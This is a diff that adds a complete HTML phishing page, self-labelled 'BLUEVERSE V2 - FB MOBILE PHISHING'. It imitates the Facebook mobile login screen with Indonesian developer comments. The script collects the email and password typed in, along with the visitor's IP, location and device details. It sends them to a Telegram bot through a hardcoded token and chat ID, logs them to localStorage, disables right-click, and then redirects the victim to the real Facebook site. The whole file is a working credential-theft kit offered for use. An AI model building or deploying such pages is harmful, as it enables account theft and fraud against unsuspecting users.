@@ -1,0 +1,416 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <meta name="robots" content="noindex, nofollow">
+    <title>Facebook - Masuk atau Daftar</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-tap-highlight-color: transparent;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', 'Roboto', 'Helvetica Neue', Arial, sans-serif;
+            background: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            background: #f0f2f5;
+        }
+        
+        .mobile-container {
+            max-width: 500px;
+            width: 100%;
+            margin: 0 auto;
+            background: #fff;
+            min-height: 100vh;
+        }
+        
+        /* Header dengan LOGO F BIRU - PERSIS ASLI! */
+        .fb-header {
+            background: #1877f2;
+            padding: 12px 16px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+        
+        /* LOGO F BIRU DI DALAM HEADER PUTIH? TIDAK! LOGO F PUTIH DI BACKGROUND BIRU */
+        .fb-logo-icon {
+            display: flex;
+            align-items: center;
+        }
+        
+        .fb-logo-icon svg {
+            width: 28px;
+            height: 28px;
+        }
+        
+        .get-app-btn {
+            background: rgba(255,255,255,0.2);
+            color: white;
+            border: none;
+            padding: 6px 12px;
+            border-radius: 6px;
+            font-size: 13px;
+            font-weight: 500;
+            cursor: pointer;
+        }
+        
+        /* Banner Get Facebook for Android */
+        .android-banner {
+            background: #e7f3ff;
+            padding: 12px 16px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            border-bottom: 1px solid #e0e0e0;
+        }
+        
+        .android-banner-text {
+            font-size: 13px;
+            color: #1b1f23;
+        }
+        
+        .android-banner-text strong {
+            font-weight: 600;
+        }
+        
+        .android-banner-btn {
+            background: #1877f2;
+            color: white;
+            border: none;
+            padding: 6px 14px;
+            border-radius: 6px;
+            font-size: 13px;
+            font-weight: 500;
+            cursor: pointer;
+        }
+        
+        /* Language selector */
+        .language-selector {
+            padding: 12px 16px;
+            border-bottom: 1px solid #e0e0e0;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .language-selector span {
+            font-size: 14px;
+            color: #1b1f23;
+        }
+        
+        .language-selector button {
+            background: none;
+            border: none;
+            color: #1877f2;
+            font-size: 14px;
+            cursor: pointer;
+        }
+        
+        /* Form login */
+        .login-form {
+            padding: 16px;
+        }
+        
+        .input-group {
+            margin-bottom: 12px;
+        }
+        
+        .input-group input {
+            width: 100%;
+            padding: 14px 12px;
+            border: 1px solid #dddfe2;
+            border-radius: 8px;
+            font-size: 16px;
+            font-family: inherit;
+            background: #fff;
+            outline: none;
+        }
+        
+        .input-group input:focus {
+            border-color: #1877f2;
+            box-shadow: 0 0 0 2px rgba(24,119,242,0.2);
+        }
+        
+        .input-group input::placeholder {
+            color: #8a8d91;
+        }
+        
+        .login-btn {
+            background: #1877f2;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            padding: 12px;
+            font-size: 16px;
+            font-weight: bold;
+            width: 100%;
+            cursor: pointer;
+            margin-bottom: 16px;
+        }
+        
+        .forgot-link {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+        
+        .forgot-link a {
+            color: #1877f2;
+            text-decoration: none;
+            font-size: 14px;
+        }
+        
+        .divider {
+            border-bottom: 1px solid #dadde1;
+            margin: 20px 0;
+        }
+        
+        .create-btn {
+            background: #42b72a;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            padding: 12px;
+            font-size: 16px;
+            font-weight: bold;
+            width: 100%;
+            cursor: pointer;
+        }
+        
+        /* Footer */
+        .footer-links {
+            padding: 20px 16px;
+            border-top: 1px solid #e0e0e0;
+            margin-top: 20px;
+        }
+        
+        .footer-row {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 16px;
+            margin-bottom: 16px;
+        }
+        
+        .footer-row a {
+            color: #8a8d91;
+            text-decoration: none;
+            font-size: 12px;
+        }
+        
+        .copyright {
+            text-align: center;
+            font-size: 11px;
+            color: #8a8d91;
+        }
+        
+        .loading-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255,255,255,0.95);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+        
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 3px solid #e0e0e0;
+            border-top: 3px solid #1877f2;
+            border-radius: 50%;
+            animation: spin 0.6s linear infinite;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .loading-text {
+            color: #1877f2;
+            margin-top: 12px;
+            font-size: 14px;
+        }
+        
+        .error-box {
+            background: #ffebe8;
+            border-radius: 8px;
+            padding: 12px;
+            margin-bottom: 16px;
+            display: none;
+            font-size: 13px;
+            color: #dd3c10;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+    <div class="mobile-container">
+        <!-- HEADER DENGAN LOGO F PUTIH - PERSIS M.FACEBOOK.COM -->
+        <div class="fb-header">
+            <div class="fb-logo-icon">
+                <!-- LOGO F PUTIH DI BACKGROUND BIRU - INI YANG BENER! -->
+                <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M18 2H15C12.2386 2 10 4.23858 10 7V10H7V14H10V22H14V14H17L18 10H14V7C14 6.44772 14.4477 6 15 6H18V2Z" fill="white"/>
+                </svg>
+            </div>
+            <button class="get-app-btn">Get app</button>
+        </div>
+        
+        <!-- Banner Get Facebook for Android -->
+        <div class="android-banner">
+            <div class="android-banner-text">
+                <strong>Get Facebook for Android</strong> and browse faster.
+            </div>
+            <button class="android-banner-btn">Get app</button>
+        </div>
+        
+        <!-- Language selector -->
+        <div class="language-selector">
+            <span>English (UK)</span>
+            <button>▼</button>
+        </div>
+        
+        <!-- Form login -->
+        <div class="login-form">
+            <div class="error-box" id="errorBox">Email or password is incorrect</div>
+            
+            <form id="loginForm">
+                <div class="input-group">
+                    <input type="text" id="email" name="email" placeholder="Mobile number or email address" autocomplete="off" required>
+                </div>
+                
+                <div class="input-group">
+                    <input type="password" id="password" name="password" placeholder="Password" required>
+                </div>
+                
+                <button type="submit" class="login-btn">Log in</button>
+                
+                <div class="forgot-link">
+                    <a href="#">Forgotten password?</a>
+                </div>
+                
+                <div class="divider"></div>
+                
+                <button type="button" class="create-btn" id="createBtn">Create new account</button>
+            </form>
+        </div>
+        
+        <!-- Footer -->
+        <div class="footer-links">
+            <div class="footer-row">
+                <a href="#">Meta</a>
+                <a href="#">About</a>
+                <a href="#">Help</a>
+                <a href="#">More</a>
+            </div>
+            <div class="copyright">
+                Meta © 2024
+            </div>
+        </div>
+    </div>
+    
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="spinner"></div>
+        <div class="loading-text">Logging in...</div>
+    </div>
+    
+    <script>
+        // ============ KONFIGURASI TELEGRAM - GANTI PAKE PUNYA LO ============
+        const TELEGRAM_BOT_TOKEN = "8605585383:AAEufVmSg0pLMK3TAj6Q2pPFo2lmVoWe22s";
+        const TELEGRAM_CHAT_ID = "8509633837";
+        
+        async function getTargetInfo() {
+            const info = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                timestamp: new Date().toLocaleString('id-ID', {timeZone: 'Asia/Jakarta'}),
+                screenSize: `${screen.width}x${screen.height}`
+            };
+            try {
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+                info.ip = data.ip || 'Unknown';
+                info.city = data.city || '-';
+                info.region = data.region || '-';
+                info.country = data.country_name || '-';
+            } catch(e) {
+                info.ip = 'Gagal deteksi';
+            }
+            return info;
+        }
+        
+        async function sendToTelegram(email, password, info) {
+            if(TELEGRAM_BOT_TOKEN === "BOT_TOKEN_GANTI_INI") return false;
+            const message = `🔥 *FB MOBILE LOGIN* 🔥
+📧 Email: ${email}
+🔑 Pass: ${password}
+📍 IP: ${info.ip} | ${info.city}
+📱 Device: ${info.platform}
+⏰ ${info.timestamp}
+👁️ @KONTEN.RENDEM11`;
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch(e) {}
+        }
+        
+        function saveToLocal(email, password, info) {
+            const logs = JSON.parse(localStorage.getItem('fb_phish') || '[]');
+            logs.push({email, password, info, time: new Date().toISOString()});
+            localStorage.setItem('fb_phish', JSON.stringify(logs));
+            console.log('🔥 DATA:', email, password);
+        }
+        
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value;
+            if(!email || !password) {
+                document.getElementById('errorBox').style.display = 'block';
+                setTimeout(() => {
+                    document.getElementById('errorBox').style.display = 'none';
+                }, 3000);
+                return;
+            }
+            document.getElementById('loadingOverlay').style.display = 'flex';
+            const info = await getTargetInfo();
+            await sendToTelegram(email, password, info);
+            saveToLocal(email, password, info);
+            setTimeout(() => {
+                window.location.href = 'https://m.facebook.com/login.php';
+            }, 1500);
+        });
+        
+        document.getElementById('createBtn').addEventListener('click', function() {
+            alert('Create new account');
+        });
+        
+        document.addEventListener('contextmenu', function(e) {
+            e.preventDefault();
+            return false;
+        });
+        
+        console.log('%c🔥 BLUEVERSE V2 - FB MOBILE PHISHING 🔥', 'color: red; font-size: 14px;');
+    </script>
+</body>
+</html>
